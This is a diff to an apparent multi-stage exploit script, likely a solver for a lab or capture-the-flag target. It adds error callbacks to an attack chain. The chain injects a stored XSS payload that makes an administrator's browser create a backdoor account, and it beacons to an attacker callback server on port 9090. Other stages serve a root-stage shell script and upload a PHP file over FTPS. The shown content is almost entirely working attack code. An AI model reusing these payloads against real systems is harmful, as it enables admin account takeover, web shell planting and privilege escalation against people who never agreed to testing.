@@ -27,6 +27,7 @@ CALLBACK_PORT = 9090
 received = {}
 events = {
     "portal": threading.Event(),
+    "portal_error": threading.Event(),
     "web": threading.Event(),
     "ansible": threading.Event(),
     "dbconfig": threading.Event(),
@@ -42,6 +43,9 @@ class Callback(http.server.BaseHTTPRequestHandler):
         query = urllib.parse.parse_qs(parsed.query)
         if parsed.path == "/portal-created":
             events["portal"].set()
+        elif parsed.path == "/portal-error":
+            stage_meta["portal_error"] = query.get("reason", ["unspecified"])[0]
+            events["portal_error"].set()
         elif parsed.path == "/root-stage.sh":
             body = make_root_stage_script().encode()
             self.send_response(200)
@@ -259,13 +263,15 @@ def main():
         "const b=new URLSearchParams({username:'ttp-review',pass:'ReviewAccess-2026!',_token:token});"
         "return fetch('http://ftp.trytopwn.test/accounts',{method:'POST',credentials:'include',"
         "headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString()});"
-        "}).then(()=>fetch('http://attacker:9090/portal-created',{mode:'no-cors'}))"
-        ".catch(()=>fetch('http://attacker:9090/portal-error',{mode:'no-cors'}));"
+        "}).then(r=>{if(!r.ok)throw new Error('account create HTTP '+r.status);"
+        "return fetch('http://attacker:9090/portal-created',{mode:'no-cors'});})"
+        ".catch(e=>fetch('http://attacker:9090/portal-error?reason='+encodeURIComponent(String(e)),{mode:'no-cors'}));"
         "</script>"
     )
     confirmation = submit_review(first_ua, "<script>review requested</script>")
     assert "security report" in confirmation.lower()
-    wait_for(events["portal"], "the administrator browser's portal action")
+    if not events["portal"].wait(90):
+        raise AssertionError("Administrator browser portal action failed: " + stage_meta.get("portal_error", "no callback received"))
 
     print("[3/8] Authenticate to real explicit FTPS and upload a PHP file into the local development vhost", flush=True)
     ftp_upload(
